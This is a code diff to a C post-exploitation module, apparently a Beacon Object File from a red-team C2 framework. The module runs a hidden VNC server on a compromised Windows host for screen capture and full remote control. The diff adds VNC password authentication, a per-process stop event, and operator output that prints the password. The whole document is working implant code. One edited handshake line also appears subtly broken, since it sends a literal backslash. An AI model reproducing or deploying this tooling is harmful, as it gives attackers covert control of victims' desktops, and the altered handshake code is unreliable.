@@ -23,7 +23,8 @@
  * Build: x86_64-w64-mingw32-gcc -c -fPIC -O2 -fno-stack-protector
  *        desktop_vnc.c -o desktop_vnc.x64.o
  *
- * License: GNU GPL v3 (educational use).
+ * SPDX-License-Identifier: LicenseRef-AGPL-NOAI-1.0
+ * Licensed under the AGPLv3 + NOAI terms (LICENSE: AGPL-NOAI-1.0).
  */
 
 #define WIN32_LEAN_AND_MEAN
@@ -35,7 +36,6 @@
 
 #define DVNC_MAX_B64 (190 * 1024)
 #define DVNC_CHUNK (2048)
-#define DVNC_EVENT_NAME "Local\\LzDesktopVncStop"
 #define DVNC_DEFAULT_PORT 5900
 #define DVNC_DEFAULT_SCALE 50
 #define DVNC_POLL_MS 200
@@ -43,6 +43,7 @@
 
 extern void BeaconOutput(int type, const char *data, int len);
 extern void BeaconPrintf(int type, const char *fmt, ...);
+extern void BofPinSections(void);
 
 extern void *__imp_WSAStartup;
 extern void *__imp_WSASocketA;
@@ -65,6 +66,7 @@ extern void *__imp_CreateThread;
 extern void *__imp_Sleep;
 extern void *__imp_CloseHandle;
 extern void *__imp_GetTickCount64;
+extern void *__imp_GetCurrentProcessId;
 
 typedef int (WINAPI *wsastartup_t)(WORD, void *);
 typedef SOCKET (WINAPI *wsasocket_t)(int, int, int, void *, unsigned int, DWORD);
@@ -94,7 +96,7 @@ typedef BOOL (WINAPI *set_cursor_pos_t)(int, int);
 typedef short (WINAPI *vk_key_scan_t)(char);
 typedef int (WINAPI *setsockopt_t)(SOCKET, int, int, const char *, int);
 typedef DWORD (WINAPI *wait_for_object_t)(HANDLE, DWORD);
-typedef HANDLE (WINAPI *create_event_t)(void *, int, int, int, const char *);
+typedef HANDLE (WINAPI *create_event_t)(void *, int, int, const char *);
 typedef HANDLE (WINAPI *open_event_t)(DWORD, int, const char *);
 typedef BOOL (WINAPI *set_event_t)(HANDLE);
 typedef unsigned long long (WINAPI *tick_t)(void);
@@ -136,6 +138,8 @@ typedef struct
     int frame_bytes;
     unsigned short *frame;
     unsigned short *previous;
+    char password[16];
+    char event_name[64];
 } vnc_ctx_t;
 
 static void *heap_get(SIZE_T size)
@@ -596,26 +600,150 @@ static void put_u32(char *dst, int value)
     dst[3] = (char)(value & 0xFF);
 }
 
+static unsigned char bitrev8(unsigned char b)
+{
+    b = (unsigned char)(((b & 0xF0) >> 4) | ((b & 0x0F) << 4));
+    b = (unsigned char)(((b & 0xCC) >> 2) | ((b & 0x33) << 2));
+    b = (unsigned char)(((b & 0xAA) >> 1) | ((b & 0x55) << 1));
+    return b;
+}
+
+static void make_event_name(char *out, int cap)
+{
+    DWORD pid = ((DWORD (WINAPI *)(void))__imp_GetCurrentProcessId)();
+    const char *prefix = "Local\\LzDvnc";
+    int n = 0;
+    while (prefix[n] && n < cap - 1) { out[n] = prefix[n]; n++; }
+    char hex[9];
+    int h = 0;
+    do { DWORD d = pid & 0xF; hex[h++] = (char)(d < 10 ? '0' + d : 'a' + (d - 10)); pid >>= 4; } while (pid && h < 8);
+    while (h > 0 && n < cap - 1) out[n++] = hex[--h];
+    const char *suffix = "Stop";
+    for (int i = 0; suffix[i] && n < cap - 1; i++) out[n++] = suffix[i];
+    out[n] = 0;
+}
+
+static int vnc_des_encrypt(const char *password, const unsigned char challenge[16], unsigned char out[16])
+{
+    void *bcrypt = load_module("bcrypt.dll");
+    if (!bcrypt) return 0;
+    typedef LONG (WINAPI *pBCryptOpenAlgorithmProvider)(void **, const wchar_t *, const wchar_t *, DWORD, DWORD);
+    typedef LONG (WINAPI *pBCryptSetProperty)(void *, const wchar_t *, unsigned char *, DWORD, DWORD);
+    typedef LONG (WINAPI *pBCryptGenerateSymmetricKey)(void *, void **, unsigned char *, DWORD, unsigned char *, DWORD, DWORD);
+    typedef LONG (WINAPI *pBCryptEncrypt)(void *, unsigned char *, DWORD, void *, unsigned char *, DWORD, unsigned char *, DWORD, DWORD *, DWORD);
+    typedef LONG (WINAPI *pBCryptDestroyKey)(void *);
+    typedef LONG (WINAPI *pBCryptCloseAlgorithmProvider)(void *, DWORD);
+
+    pBCryptOpenAlgorithmProvider open_prov = (pBCryptOpenAlgorithmProvider)proc_addr(bcrypt, "BCryptOpenAlgorithmProvider");
+    pBCryptSetProperty set_prop = (pBCryptSetProperty)proc_addr(bcrypt, "BCryptSetProperty");
+    pBCryptGenerateSymmetricKey gen_key = (pBCryptGenerateSymmetricKey)proc_addr(bcrypt, "BCryptGenerateSymmetricKey");
+    pBCryptEncrypt encrypt = (pBCryptEncrypt)proc_addr(bcrypt, "BCryptEncrypt");
+    pBCryptDestroyKey destroy_key = (pBCryptDestroyKey)proc_addr(bcrypt, "BCryptDestroyKey");
+    pBCryptCloseAlgorithmProvider close_prov = (pBCryptCloseAlgorithmProvider)proc_addr(bcrypt, "BCryptCloseAlgorithmProvider");
+    if (!open_prov || !set_prop || !gen_key || !encrypt || !destroy_key || !close_prov)
+        return 0;
+
+    void *hAlg = NULL;
+    void *hKey = NULL;
+    if (open_prov(&hAlg, L"DES", NULL, 0, 0) != 0) return 0;
+    if (set_prop(hAlg, L"ChainingMode", (unsigned char *)L"ChainingModeECB", sizeof(L"ChainingModeECB"), 0) != 0)
+    {
+        close_prov(hAlg, 0);
+        return 0;
+    }
+    unsigned char key[8];
+    for (int i = 0; i < 8; i++)
+        key[i] = bitrev8((unsigned char)(password && password[i] ? password[i] : 0));
+    if (gen_key(hAlg, &hKey, NULL, 0, key, 8, 0) != 0)
+    {
+        close_prov(hAlg, 0);
+        return 0;
+    }
+    unsigned char tmp[16];
+    DWORD outlen = 0;
+    LONG st = encrypt(hKey, (unsigned char *)challenge, 16, NULL, NULL, 0, tmp, 16, &outlen, 0);
+    destroy_key(hKey);
+    close_prov(hAlg, 0);
+    if (st != 0 || outlen != 16) return 0;
+    for (int i = 0; i < 16; i++) out[i] = tmp[i];
+    return 1;
+}
+
+static void random_challenge(unsigned char out[16])
+{
+    void *adv = load_module("advapi32.dll");
+    typedef unsigned char (WINAPI *pSystemFunction036)(void *, unsigned long);
+    pSystemFunction036 rnd = (pSystemFunction036)proc_addr(adv, "SystemFunction036");
+    if (rnd && rnd(out, 16)) return;
+    unsigned long long v = ((unsigned long long (WINAPI *)(void))__imp_GetTickCount64)();
+    v ^= ((unsigned long long)((DWORD (WINAPI *)(void))__imp_GetCurrentProcessId)()) << 32;
+    for (int i = 0; i < 16; i++)
+    {
+        v = v * 6364136223846793005ULL + 1442695040888963407ULL;
+        out[i] = (unsigned char)(v >> 33);
+    }
+}
+
+static void gen_password(char out[9])
+{
+    unsigned long long v = ((unsigned long long (WINAPI *)(void))__imp_GetTickCount64)();
+    v ^= ((unsigned long long)((DWORD (WINAPI *)(void))__imp_GetCurrentProcessId)()) << 21;
+    const char *alphabet = "abcdefghijkmnpqrstuvwxyz23456789";
+    for (int i = 0; i < 8; i++)
+    {
+        v = v * 6364136223846793005ULL + 1442695040888963407ULL;
+        out[i] = alphabet[(v >> 33) & 31];
+    }
+    out[8] = 0;
+}
+
 static int rfb_handshake(SOCKET client, vnc_ctx_t *ctx)
 {
     char buffer[32];
     char name[] = "LazyOwn desktop";
     int name_len = 15;
+    unsigned char challenge[16];
+    unsigned char response[16];
+    unsigned char expected[16];
 
-    if (!sock_send_all(client, "RFB 003.008\n", 12))
+    if (!sock_send_all(client, "RFB 003.008\\n", 12))
         return 0;
     if (!sock_recv_fill(client, buffer, 12))
         return 0;
     if (buffer[0] != 'R' || buffer[1] != 'F' || buffer[2] != 'B')
         return 0;
+    // Security types: exactly one, VNC Authentication (2)
     buffer[0] = 0x01;
-    buffer[1] = 0x01;
+    buffer[1] = 0x02;
     if (!sock_send_all(client, buffer, 2))
         return 0;
     if (!sock_recv_fill(client, buffer, 1))
         return 0;
-    if (buffer[0] != 0x01)
+    if ((unsigned char)buffer[0] != 0x02)
         return 0;
+
+    random_challenge(challenge);
+    if (!sock_send_all(client, (const char *)challenge, 16))
+        return 0;
+    if (!sock_recv_fill(client, (char *)response, 16))
+        return 0;
+    if (!vnc_des_encrypt(ctx->password, challenge, expected))
+    {
+        put_u32(buffer, 1);
+        sock_send_all(client, buffer, 4);
+        return 0;
+    }
+    int ok = 1;
+    for (int i = 0; i < 16; i++)
+        if (response[i] != expected[i]) ok = 0;
+    if (!ok)
+    {
+        put_u32(buffer, 1);
+        sock_send_all(client, buffer, 4);
+        put_u32(buffer, 0);
+        sock_send_all(client, buffer, 4);
+        return 0;
+    }
     memzero(buffer, 4);
     if (!sock_send_all(client, buffer, 4))
         return 0;
@@ -842,7 +970,7 @@ static void serve_client(SOCKET client, vnc_ctx_t *ctx)
     int running = 1;
     unsigned char prev_mask = 0;
     wait_for_object_t wait_fn = (wait_for_object_t)ctx->api.wait_for_single_object;
-    HANDLE stop_event = (HANDLE)((open_event_t)ctx->api.open_event)(EVENT_MODIFY_STATE, FALSE, DVNC_EVENT_NAME);
+    HANDLE stop_event = (HANDLE)((open_event_t)ctx->api.open_event)(EVENT_MODIFY_STATE, FALSE, ctx->event_name);
     select_t do_select = (select_t)__imp_select;
     ioctlsocket_t do_ioctl = (ioctlsocket_t)__imp_ioctlsocket;
     recv_t do_recv = (recv_t)__imp_recv;
@@ -937,7 +1065,7 @@ static DWORD WINAPI vnc_server_thread(void *arg)
     HANDLE stop_event = NULL;
 
     if (api->create_event)
-        stop_event = ((create_event_t)api->create_event)(NULL, TRUE, FALSE, FALSE, DVNC_EVENT_NAME);
+        stop_event = ((create_event_t)api->create_event)(NULL, TRUE, FALSE, ctx->event_name);
     if (!ctx->frame || !ctx->previous)
     {
         BeaconPrintf(CALLBACK_ERROR, "[dvnc] frame buffers missing\n");
@@ -1003,6 +1131,15 @@ static void go_serve(const char *args)
         full_control = 1;
     if (port <= 0 || port > 65535)
         port = DVNC_DEFAULT_PORT;
+    char chosen_pass[9] = {0};
+    if (token_count > 3 && tokens[3][0])
+    {
+        for (int i = 0; i < 8 && tokens[3][i]; i++) chosen_pass[i] = tokens[3][i];
+    }
+    else
+    {
+        gen_password(chosen_pass);
+    }
 
     fill_api(&api);
     if (!api.get_dc || !api.bit_blt || !api.get_dibits || !api.wait_for_single_object)
@@ -1031,6 +1168,8 @@ static void go_serve(const char *args)
     ctx->api = api;
     ctx->full_control = full_control;
     ctx->port = port;
+    for (int i = 0; i < 9; i++) ctx->password[i] = chosen_pass[i];
+    make_event_name(ctx->event_name, sizeof(ctx->event_name));
     ctx->screen_w = ((getsystemmetrics_t)api.get_system_metrics)(0);
     ctx->screen_h = ((getsystemmetrics_t)api.get_system_metrics)(1);
     if (ctx->screen_w <= 0 || ctx->screen_h <= 0)
@@ -1092,6 +1231,7 @@ static void go_serve(const char *args)
         return;
     }
 
+    BofPinSections();
     thread = ((make_thread_t)__imp_CreateThread)(NULL, 0, vnc_server_thread, ctx, 0, NULL);
     if (!thread)
     {
@@ -1105,6 +1245,7 @@ static void go_serve(const char *args)
     close_handle(thread);
     BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] RFB serving :%d as %s (%dx%d frame)\n",
                  port, full_control ? "full" : "view-only", ctx->frame_w, ctx->frame_h);
+    BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] VNC auth password: %s\n", ctx->password);
     BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] connect: vncviewer <rhost>:%d | stop: bof_run desktop_vnc <beacon> stop\n", port);
 }
 
@@ -1118,7 +1259,9 @@ static void go_stop(void)
         BeaconPrintf(CALLBACK_ERROR, "[dvnc] event APIs missing\n");
         return;
     }
-    stop_event = ((open_event_t)api.open_event)(EVENT_MODIFY_STATE, FALSE, DVNC_EVENT_NAME);
+    char event_name[64];
+    make_event_name(event_name, sizeof(event_name));
+    stop_event = ((open_event_t)api.open_event)(EVENT_MODIFY_STATE, FALSE, event_name);
     if (!stop_event)
     {
         BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] no active vnc server found\n");
@@ -1138,7 +1281,7 @@ void go(char *args, int alen)
     parse_tokens(args, tokens, &token_count);
     if (token_count == 0)
     {
-        BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] usage: snap [scale] | serve [port] [view|full] | stop\n");
+        BeaconPrintf(CALLBACK_OUTPUT, "[dvnc] usage: snap [scale] | serve [port] [view|full] [password] | stop\n");
         return;
     }
     if (tokens[0][0] == 's' || tokens[0][0] == 'S')
